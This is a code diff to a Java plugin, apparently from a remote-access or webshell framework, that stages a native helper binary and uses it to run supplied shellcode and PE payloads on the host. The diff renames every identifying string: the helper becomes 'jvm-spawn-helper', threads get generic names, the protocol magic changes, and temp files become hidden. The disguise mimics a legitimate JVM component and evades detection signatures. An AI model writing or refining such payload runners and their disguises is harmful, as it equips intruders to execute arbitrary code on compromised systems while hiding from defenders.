@@ -19,15 +19,15 @@ import java.util.Locale;
 import java.util.Map;
 
 /**
- * NoOne isolated native helper runner (native.loader.helper v1.0.0) backing native.loader v1.0.0.
+ * Isolated native helper runner (native.loader.helper v1.0.0) backing native.loader v1.0.0.
  *
  * Single top-level class, Java 1.5 compatible (major 49.0), zero inner/anonymous/synthetic classes.
  */
 public final class JavaCodeExecNativeHelperPlugin implements Runnable {
 
-    private static final int NNHP_MODE_PROBE = 1;
-    private static final int NNHP_MODE_SHELLCODE = 2;
-    private static final int NNHP_MODE_PE = 3;
+    private static final int HLP_MODE_PROBE = 1;
+    private static final int HLP_MODE_SHELLCODE = 2;
+    private static final int HLP_MODE_PE = 3;
     private static final int MAX_COMBINED_OUTPUT_BYTES = 160 * 1024;
     private static final int MAX_FILE_PAYLOAD_BYTES = 16 * 1024 * 1024;
     private static final int DEFAULT_TIMEOUT_MS = 10000;
@@ -380,7 +380,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
             try { host.equals(new Object[]{"host_id", hid}); } catch (Throwable ignored) {}
             if (hid[0] != null) hostId = String.valueOf(hid[0]);
         }
-        File dir = new File(baseDir, "noone-helper-" + hostId + "-" + randomHex(3));
+        File dir = new File(baseDir, "rt-hlp-" + hostId + "-" + randomHex(3));
         if (!dir.mkdirs() && !dir.isDirectory()) {
             setErr(out, "staging_not_writable", "cannot create helper staging dir: " + dir.getPath());
             return null;
@@ -390,7 +390,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
             dir = new File(canonDir);
         }
         boolean isWin = "windows".equals(normalizeOs(System.getProperty("os.name", "")));
-        String fname = isWin ? "noone-native-helper.exe" : "noone-native-helper";
+        String fname = isWin ? "jvm-spawn-helper.exe" : "jvm-spawn-helper";
         File bin = new File(dir, fname);
         FileOutputStream fos = new FileOutputStream(bin);
         try {
@@ -466,7 +466,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         if (isTrue(argString(args, "verify_helper", "0")) || args.get("helper_bytes") instanceof byte[]) {
             File bin = ensureHelperStaged(args, out);
             if (bin == null) return;
-            runHelperFrame(bin, NNHP_MODE_PROBE, 0, 0, new byte[0], new byte[0], 5000, out);
+            runHelperFrame(bin, HLP_MODE_PROBE, 0, 0, new byte[0], new byte[0], 5000, out);
             out.put("helper_path", bin.getPath());
             out.put("helper_sha256", stagedHelperSha);
             out.put("helper_staged", "1");
@@ -499,7 +499,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         int entryOffset = parseInt(argString(args, "entry_offset", "0"), 0);
         byte[] argBytes = args.get("arg_bytes") instanceof byte[] ? (byte[]) args.get("arg_bytes") : utf8Bytes(argString(args, "arg_text", ""));
         int timeoutMs = parseTimeoutMs(argString(args, "timeout_ms", ""));
-        runHelperFrame(bin, NNHP_MODE_SHELLCODE, 0, entryOffset, payload, argBytes, timeoutMs, out);
+        runHelperFrame(bin, HLP_MODE_SHELLCODE, 0, entryOffset, payload, argBytes, timeoutMs, out);
         out.put("execution_mode", "helper");
         out.put("payload_bytes", String.valueOf(payload.length));
     }
@@ -622,12 +622,12 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         byte[] argBytes = exportName.length() > 0 ? utf8Bytes(exportName) : new byte[0];
         int flags = exportName.length() > 0 ? 2 : 0;
         int timeoutMs = parseTimeoutMs(argString(args, "timeout_ms", ""));
-        runHelperFrame(bin, NNHP_MODE_PE, flags, 0, payload, argBytes, timeoutMs, out);
+        runHelperFrame(bin, HLP_MODE_PE, flags, 0, payload, argBytes, timeoutMs, out);
         out.put("execution_mode", "helper");
         out.put("payload_bytes", String.valueOf(payload.length));
         if (argText.length() > 0) {
             out.put("arg_text_supported", "0");
-            out.put("arg_text_note", "NNHP v1 PE mode only carries export_name in the arg frame; PE command-line arg_text is not forwarded to the PE entrypoint");
+            out.put("arg_text_note", "Helper v1 PE mode only carries export_name in the arg frame; PE command-line arg_text is not forwarded to the PE entrypoint");
         }
     }
 
@@ -694,12 +694,12 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         boolean[] sharedTrunc = new boolean[]{false};
         Object sharedLock = new Object();
 
-        Thread tOut = new Thread(new JavaCodeExecNativeHelperPlugin(proc.getInputStream(), stdoutBuf, sharedRem, sharedTrunc, sharedLock), "noone-helper-stdout");
-        Thread tErr = new Thread(new JavaCodeExecNativeHelperPlugin(proc.getErrorStream(), stderrBuf, sharedRem, sharedTrunc, sharedLock), "noone-helper-stderr");
+        Thread tOut = new Thread(new JavaCodeExecNativeHelperPlugin(proc.getInputStream(), stdoutBuf, sharedRem, sharedTrunc, sharedLock), "proc-io-out");
+        Thread tErr = new Thread(new JavaCodeExecNativeHelperPlugin(proc.getErrorStream(), stderrBuf, sharedRem, sharedTrunc, sharedLock), "proc-io-err");
         JavaCodeExecNativeHelperPlugin waiter = new JavaCodeExecNativeHelperPlugin(proc);
-        Thread tWait = new Thread(waiter, "noone-helper-wait");
+        Thread tWait = new Thread(waiter, "proc-wait");
         JavaCodeExecNativeHelperPlugin watchdog = new JavaCodeExecNativeHelperPlugin(proc, timeoutMs);
-        Thread tDog = new Thread(watchdog, "noone-helper-watchdog");
+        Thread tDog = new Thread(watchdog, "proc-guard");
         tOut.setDaemon(true);
         tErr.setDaemon(true);
         tWait.setDaemon(true);
@@ -712,7 +712,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         OutputStream stdin = proc.getOutputStream();
         try {
             byte[] hdr = new byte[20];
-            hdr[0] = 'N'; hdr[1] = 'N'; hdr[2] = 'H'; hdr[3] = 'P';
+            hdr[0] = 'R'; hdr[1] = 'T'; hdr[2] = 'H'; hdr[3] = 'P';
             hdr[4] = 1;
             hdr[5] = (byte) mode;
             writeBE16(hdr, 6, flags);
@@ -781,7 +781,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
             return;
         }
 
-        String[] parsedErr = scanNnhpErrorLine(stderrStr);
+        String[] parsedErr = scanHelperErrorLine(stderrStr);
         if (parsedErr != null) {
             setErr(out, parsedErr[0], parsedErr[1]);
             return;
@@ -795,14 +795,14 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         out.put("ok", "1");
     }
 
-    private static String[] scanNnhpErrorLine(String stderrStr) {
-        if (stderrStr == null || stderrStr.indexOf("NNHP_ERR:") < 0) return null;
+    private static String[] scanHelperErrorLine(String stderrStr) {
+        if (stderrStr == null || stderrStr.indexOf("HLP_ERR:") < 0) return null;
         String[] lines = stderrStr.split("\\r?\\n");
         for (int i = 0; i < lines.length; i++) {
             String ln = lines[i].trim();
-            int pos = ln.indexOf("NNHP_ERR:");
+            int pos = ln.indexOf("HLP_ERR:");
             if (pos < 0) continue;
-            String rest = ln.substring(pos + 9);
+            String rest = ln.substring(pos + 8);
             int c1 = rest.indexOf(':');
             if (c1 > 0) {
                 String ec = rest.substring(0, c1).trim();
@@ -1092,7 +1092,7 @@ public final class JavaCodeExecNativeHelperPlugin implements Runnable {
         if (dir == null || !dir.isDirectory()) return false;
         File p = null;
         try {
-            p = File.createTempFile("noone-hlp-probe-", ".tmp", dir);
+            p = File.createTempFile(".hlp-tmp-", ".tmp", dir);
             FileOutputStream fos = new FileOutputStream(p);
             fos.write(1);
             fos.close();
